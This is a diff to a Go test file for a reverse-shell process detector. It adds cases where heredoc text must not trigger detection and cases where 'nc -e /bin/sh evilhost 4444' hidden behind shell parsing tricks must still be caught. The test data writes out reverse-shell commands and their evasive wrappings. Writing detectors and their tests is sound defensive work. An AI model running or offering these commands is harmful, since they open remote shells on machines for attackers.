@@ -313,6 +313,7 @@ func TestDetectReverseShells(t *testing.T) {
 		{name: "heredoc body in a shell payload", processes: []Process{{PID: 1, User: "1000", Command: "bash -c cat > notes.md <<EOF\nbash -i is flagged\nnc -e /bin/sh x 1\nEOF", Name: "bash"}}, wantCount: 0},
 		{name: "quoted heredoc body in a shell payload", processes: []Process{{PID: 1, User: "1000", Command: "bash -c cat <<'EOF' > notes.md\nbash -i; nc -e /bin/sh x 1\nEOF\necho done", Name: "bash"}}, wantCount: 0},
 		{name: "tab-stripped heredoc body in a shell payload", processes: []Process{{PID: 1, User: "1000", Command: "sh -c if true; then\n\tcat <<-END\n\tbash -i\n\tEND\nfi", Name: "sh"}}, wantCount: 0},
+		{name: "heredoc with a comment on its operator line", processes: []Process{{PID: 1, User: "1000", Command: "bash -c cat > f <<'EOF' # write config\nbash -i\nEOF", Name: "bash"}}, wantCount: 0},
 		{name: "heredoc body in an eval'd payload", processes: []Process{{PID: 1, User: "1000", Command: "bash -c eval 'tee x.md <<\"EOF\"\nsocat tcp:10.0.0.1:4444 exec:sh\nEOF'", Name: "bash"}}, wantCount: 0},
 		// Real forms fire, also inside a shell payload, through busybox, after
 		// interpreter options or with an argv[0] that doesn't name the program.
@@ -347,6 +348,12 @@ func TestDetectReverseShells(t *testing.T) {
 		{name: "nc -e after a shift in arithmetic", processes: []Process{{PID: 1, User: "1000", Command: "sh -c x=$((1<<2))\nnc -e /bin/sh evilhost 4444", Name: "sh"}}, wantCount: 1},
 		{name: "nc -e after a here-string", processes: []Process{{PID: 1, User: "1000", Command: "bash -c cat <<<EOF\nnc -e /bin/sh evilhost 4444", Name: "bash"}}, wantCount: 1},
 		{name: "nc -e after a heredoc operator in a comment", processes: []Process{{PID: 1, User: "1000", Command: "sh -c # see <<EOF\nnc -e /bin/sh evilhost 4444", Name: "sh"}}, wantCount: 1},
+		{name: "nc -e after a # inside a word", processes: []Process{{PID: 1, User: "1000", Command: `sh -c echo \ #; nc -e /bin/sh evilhost 4444`, Name: "sh"}}, wantCount: 1},
+		{name: "nc -e after a # behind a line continuation", processes: []Process{{PID: 1, User: "1000", Command: "sh -c echo a\\\n#b; nc -e /bin/sh evilhost 4444", Name: "sh"}}, wantCount: 1},
+		{name: "nc -e after a shift in $[ ]", processes: []Process{{PID: 1, User: "1000", Command: "bash -c echo $[1<<2]\nnc -e /bin/sh evilhost 4444", Name: "bash"}}, wantCount: 1},
+		{name: "nc -e after << in a parameter expansion", processes: []Process{{PID: 1, User: "1000", Command: "bash -c echo ${x:-<<E}\nnc -e /bin/sh evilhost 4444", Name: "bash"}}, wantCount: 1},
+		{name: "nc -e in dash nested subshells", processes: []Process{{PID: 1, User: "1000", Command: "sh -c ((nc -e /bin/sh evilhost 4444))", Name: "sh"}}, wantCount: 1},
+		{name: "nc -e in a substitution inside arithmetic", processes: []Process{{PID: 1, User: "1000", Command: "bash -c echo $(( $(nc -e /bin/sh evilhost 4444) + 1 ))", Name: "bash"}}, wantCount: 1},
 		{name: "deeply nested shell payloads", processes: []Process{{PID: 1, User: "1000", Command: `sh -c eval eval eval eval eval 'echo bash -i'`, Name: "sh"}}, wantCount: 1},
 		{
 			name: "powershell TCP reverse shell stays detected",
